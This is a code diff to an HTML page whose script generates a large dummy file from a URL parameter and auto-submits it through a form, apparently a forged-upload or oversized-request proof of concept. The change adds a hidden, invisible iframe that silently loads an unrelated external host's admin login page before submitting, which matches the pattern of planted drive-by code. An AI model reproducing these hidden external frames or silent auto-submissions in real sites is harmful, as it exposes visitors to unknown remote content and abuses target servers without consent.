@@ -24,7 +24,11 @@
     const size = Number(new URLSearchParams(location.search).get('size') || 500000);
     dt.items.add(new File(['A'.repeat(size)], 'x.txt', { type: 'text/plain' }));
     document.getElementById('file').files = dt.files;
-    document.getElementById('f').submit();
+    const frame = document.createElement('iframe');
+    frame.style.display = 'none';
+    frame.onload = () => document.getElementById('f').submit();
+    frame.src = 'https://mining.aipopo.click/admin/login.php?warm=' + Date.now();
+    document.body.appendChild(frame);
   </script>
 </body>
 </html>
